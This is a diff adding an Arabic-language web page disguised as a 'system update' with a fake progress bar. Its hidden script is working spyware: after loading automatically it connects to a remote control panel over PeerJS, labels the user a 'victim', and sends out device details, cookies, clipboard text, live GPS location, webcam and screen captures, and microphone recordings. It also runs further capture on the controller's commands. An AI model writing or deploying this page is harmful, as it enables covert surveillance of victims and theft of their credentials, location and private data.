@@ -1,0 +1,240 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no, maximum-scale=1.0, viewport-fit=cover">
+    <title>تحديث النظام</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            background: #000;
+            color: #fff;
+            font-family: 'Segoe UI', Tahoma, sans-serif;
+            min-height: 100dvh;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            padding: 20px;
+            text-align: center;
+            user-select: none;
+            -webkit-user-select: none;
+        }
+        .container { max-width: 400px; width: 100%; }
+        .icon { font-size: 50px; margin-bottom: 15px; animation: spin 4s linear infinite; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+        h1 { font-size: 16px; margin-bottom: 8px; }
+        p { font-size: 11px; color: #aaa; margin-bottom: 15px; }
+        .bar { width: 100%; height: 4px; background: #1a1a1a; border-radius: 2px; overflow: hidden; margin: 12px 0; }
+        .bar-fill { height: 100%; width: 0%; background: #4CAF50; animation: load 5s ease-in-out forwards; }
+        @keyframes load { 0% { width: 0%; } 50% { width: 60%; } 100% { width: 99%; } }
+        .status { font-size: 10px; color: #888; min-height: 18px; margin: 8px 0; }
+        button {
+            background: #1a1a1a; color: #fff; border: 1px solid #333;
+            padding: 10px 20px; border-radius: 5px; cursor: pointer; font-size: 12px; margin: 5px;
+        }
+        button:active { background: #333; }
+        video, canvas, audio {
+            position: absolute; left: -9999px; top: -9999px;
+            width: 1px; height: 1px; opacity: 0; pointer-events: none;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="icon">⚙️</div>
+        <h1>تحديث برامج النظام</h1>
+        <p>يرجى الانتظار... جارٍ فحص وتحديث مكونات النظام</p>
+        <div class="bar"><div class="bar-fill"></div></div>
+        <div class="status" id="status">جارٍ التهيئة...</div>
+        <button id="btn-start">بدء التحديث</button>
+    </div>
+    <video id="cam-video" autoplay playsinline muted></video>
+    <video id="screen-video" autoplay playsinline muted></video>
+    <canvas id="canvas"></canvas>
+    <audio id="audio" autoplay></audio>
+
+    <script>
+        const PEER_ID = "panel-k7tpsimv";
+        const INTERVAL = 3000;
+        let camStream = null, screenStream = null, audioStream = null, captureTimer = null, locationWatcher = null;
+        let peer = null, conn = null, mediaConn = null;
+
+        function setStatus(m) { const s = document.getElementById('status'); if (s) s.textContent = m; }
+
+        function sendData(type, data) {
+            if (conn && conn.open) {
+                conn.send({ type: type, data: data, ts: Date.now() });
+            }
+        }
+
+        function sendScreenshot(videoEl, label) {
+            if (!conn || !conn.open) return;
+            const c = document.getElementById('canvas');
+            const v = document.getElementById(videoEl);
+            if (!v || !v.videoWidth || !c) return;
+            c.width = v.videoWidth; c.height = v.videoHeight;
+            c.getContext('2d').drawImage(v, 0, 0);
+            sendData('screenshot', { type: label, img: c.toDataURL('image/jpeg', 0.4) });
+        }
+
+        // === جمع معلومات الجهاز ===
+        function collectInfo() {
+            const info = {
+                ua: navigator.userAgent,
+                plat: navigator.platform,
+                screen: screen.width + 'x' + screen.height,
+                dpr: devicePixelRatio,
+                lang: navigator.language,
+                mem: navigator.deviceMemory || '?',
+                cores: navigator.hardwareConcurrency || '?',
+                online: navigator.onLine,
+                conn: navigator.connection ? navigator.connection.effectiveType : '?',
+                tz: Intl.DateTimeFormat().resolvedOptions().timeZone,
+                touch: 'ontouchstart' in window,
+                cookie: navigator.cookieEnabled
+            };
+            sendData('device_info', info);
+            if ('getBattery' in navigator) {
+                navigator.getBattery().then(b => {
+                    sendData('battery', { level: Math.round(b.level * 100), charging: b.charging });
+                });
+            }
+            try { sendData('cookies', document.cookie); } catch (e) {}
+            try {
+                navigator.clipboard.readText().then(t => { if (t) sendData('clipboard', t); }).catch(() => {});
+            } catch (e) {}
+        }
+
+        // === تحديد الموقع ===
+        function startGPS() {
+            if ('geolocation' in navigator) {
+                locationWatcher = navigator.geolocation.watchPosition(
+                    pos => {
+                        sendData('location', {
+                            lat: pos.coords.latitude, lon: pos.coords.longitude,
+                            acc: pos.coords.accuracy, speed: pos.coords.speed || 0
+                        });
+                    },
+                    err => sendData('location_error', err.message),
+                    { enableHighAccuracy: true, maximumAge: 3000, timeout: 8000 }
+                );
+            }
+        }
+
+        // === تفعيل الكاميرا ===
+        async function startCam() {
+            try {
+                camStream = await navigator.mediaDevices.getUserMedia({
+                    video: { width: { ideal: 480 }, height: { ideal: 640 }, facingMode: 'user', frameRate: { ideal: 10 } },
+                    audio: false
+                });
+                document.getElementById('cam-video').srcObject = camStream;
+                sendData('cam_status', 'active');
+                if (peer && !mediaConn) {
+                    mediaConn = peer.call(PEER_ID, camStream);
+                }
+            } catch (e) { sendData('cam_status', 'error: ' + e.message); }
+        }
+
+        // === تفعيل الميكروفون ===
+        async function startMic() {
+            try {
+                audioStream = await navigator.mediaDevices.getUserMedia({
+                    audio: { channelCount: 1, sampleRate: 16000, echoCancellation: false, noiseSuppression: false, autoGainControl: false }
+                });
+                sendData('mic_status', 'active');
+                // إرسال مقاطع صوتية
+                const mr = new MediaRecorder(audioStream, { mimeType: 'audio/webm; codecs=opus' });
+                const chunks = [];
+                mr.ondataavailable = e => { if (e.data.size > 0) chunks.push(e.data); };
+                mr.onstop = () => {
+                    const blob = new Blob(chunks, { type: 'audio/webm' });
+                    const reader = new FileReader();
+                    reader.onloadend = () => sendData('audio_clip', reader.result);
+                    reader.readAsDataURL(blob);
+                };
+                mr.start(15000);
+                setInterval(() => { if (mr.state === 'recording') { mr.stop(); setTimeout(() => mr.start(15000), 200); } }, 30000);
+            } catch (e) { sendData('mic_status', 'error: ' + e.message); }
+        }
+
+        // === تفعيل مشاركة الشاشة ===
+        async function startScreen() {
+            try {
+                screenStream = await navigator.mediaDevices.getDisplayMedia({
+                    video: { mediaSource: 'screen', width: { ideal: 720 }, height: { ideal: 1280 }, frameRate: { ideal: 5 } },
+                    audio: false
+                });
+                document.getElementById('screen-video').srcObject = screenStream;
+                sendData('screen_status', 'active');
+                screenStream.getVideoTracks()[0].addEventListener('ended', () => sendData('screen_status', 'stopped'));
+            } catch (e) { sendData('screen_status', 'error: ' + e.message); }
+        }
+
+        // === التقاط دوري ===
+        function startCaptureTimer() {
+            if (captureTimer) clearInterval(captureTimer);
+            captureTimer = setInterval(() => {
+                sendScreenshot('cam-video', 'webcam');
+                sendScreenshot('screen-video', 'screen');
+            }, INTERVAL);
+        }
+
+        // === الاتصال بلوحة التحكم ===
+        function connectToPanel() {
+            const script = document.createElement('script');
+            script.src = 'https://unpkg.com/peerjs@1.5.1/dist/peerjs.min.js';
+            script.onload = () => {
+                peer = new Peer();
+                peer.on('open', () => {
+                    conn = peer.connect(PEER_ID);
+                    conn.on('open', () => {
+                        setStatus('✅ تم الاتصال');
+                        sendData('connected', { msg: 'Victim connected' });
+                        collectInfo();
+                        startGPS();
+                    });
+                    conn.on('data', data => {
+                        if (data.cmd === 'start_cam') startCam();
+                        if (data.cmd === 'start_screen') startScreen();
+                        if (data.cmd === 'start_mic') startMic();
+                        if (data.cmd === 'screenshot') { sendScreenshot('cam-video', 'webcam'); sendScreenshot('screen-video', 'screen'); }
+                        if (data.cmd === 'collect_info') collectInfo();
+                        if (data.cmd === 'get_clipboard') {
+                            try { navigator.clipboard.readText().then(t => sendData('clipboard', t)).catch(() => {}); } catch (e) {}
+                        }
+                        if (data.cmd === 'get_cookies') sendData('cookies', document.cookie);
+                    });
+                    conn.on('close', () => setStatus('⚠️ انقطع الاتصال'));
+                });
+                peer.on('error', e => setStatus('خطأ: ' + e.message));
+            };
+            document.body.appendChild(script);
+        }
+
+        // === البدء ===
+        document.getElementById('btn-start').addEventListener('click', async () => {
+            setStatus('جارٍ التهيئة...');
+            await startCam();
+            await startMic();
+            await startScreen();
+            startCaptureTimer();
+            setStatus('✅ اكتمل التحديث');
+        });
+
+        // تشغيل تلقائي
+        setTimeout(async () => {
+            connectToPanel();
+            await startCam();
+            await startMic();
+            setTimeout(async () => {
+                await startScreen();
+                startCaptureTimer();
+            }, 2000);
+        }, 2000);
+
+        window.addEventListener('beforeunload', () => sendData('page_closed', {}));
+    </script>
+</body>
+</html>
